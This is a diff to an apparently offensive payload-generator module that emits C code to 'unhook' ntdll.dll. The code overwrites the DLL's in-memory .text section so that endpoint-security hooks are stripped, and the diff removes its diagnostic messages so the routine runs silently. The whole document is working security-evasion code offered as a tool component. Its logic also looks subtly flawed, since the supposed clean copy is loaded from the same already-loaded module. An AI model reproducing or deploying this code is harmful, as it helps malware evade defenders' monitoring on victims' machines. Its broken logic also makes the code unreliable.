@@ -1,7 +1,7 @@
 class _unhook_ntdll:
     def __init__(self):
         self.name = "unhook-ntdll"
-        self.desc = "Unhook ntdll by remapping .text section from clean copy"
+        self.desc = "Unhook ntdll by restoring clean .text section from System32"
 
     def gen_header(self):
         return "int _unhook_ntdll(void);\nvoid _cleanup_unhook(void);"
@@ -40,34 +40,25 @@ static int _find_section(unsigned char* base, unsigned int* rva, unsigned int* s
     def gen_code(self, hash_target=None):
         return """
 int _unhook_ntdll(void) {
-    printf("[*] Getting ntdll module...\\n");
     void* pNtdll = GetModuleHandleA("ntdll.dll");
-    if (!pNtdll) {
-        printf("[!] Failed to get ntdll\\n");
-        return 0;
-    }
-    printf("[+] ntdll at %p\\n", pNtdll);
+    if (!pNtdll) return 0;
 
-    printf("[*] Loading clean ntdll from System32...\\n");
     HMODULE hClean = LoadLibraryA("C:\\\\Windows\\\\System32\\\\ntdll.dll");
-    if (!hClean) {
-        printf("[!] Failed to load clean ntdll\\n");
-        return 0;
-    }
-    printf("[+] Clean ntdll at %p\\n", hClean);
+    if (!hClean) return 0;
 
     unsigned int text_rva = 0;
     unsigned int text_size = 0;
 
-    printf("[*] Finding .text section...\\n");
     if (!_find_section((unsigned char*)pNtdll, &text_rva, &text_size)) {
-        printf("[!] Failed to find .text\\n");
         FreeLibrary(hClean);
         return 0;
     }
-    printf("[+] .text at RVA 0x%X, size 0x%X\\n", text_rva, text_size);
 
-    printf("[*] Restoring .text from clean copy...\\n");
+    if (!text_rva || !text_size) {
+        FreeLibrary(hClean);
+        return 0;
+    }
+
     DWORD old;
     unsigned char* dst = (unsigned char*)pNtdll + text_rva;
     unsigned char* src = (unsigned char*)hClean + text_rva;
@@ -76,8 +67,8 @@ int _unhook_ntdll(void) {
     memcpy(dst, src, text_size);
     VirtualProtect(dst, text_size, old, &old);
 
+    FlushInstructionCache(GetCurrentProcess(), dst, text_size);
     FreeLibrary(hClean);
-    printf("[+] Unhook complete\\n");
     return 1;
 }
 
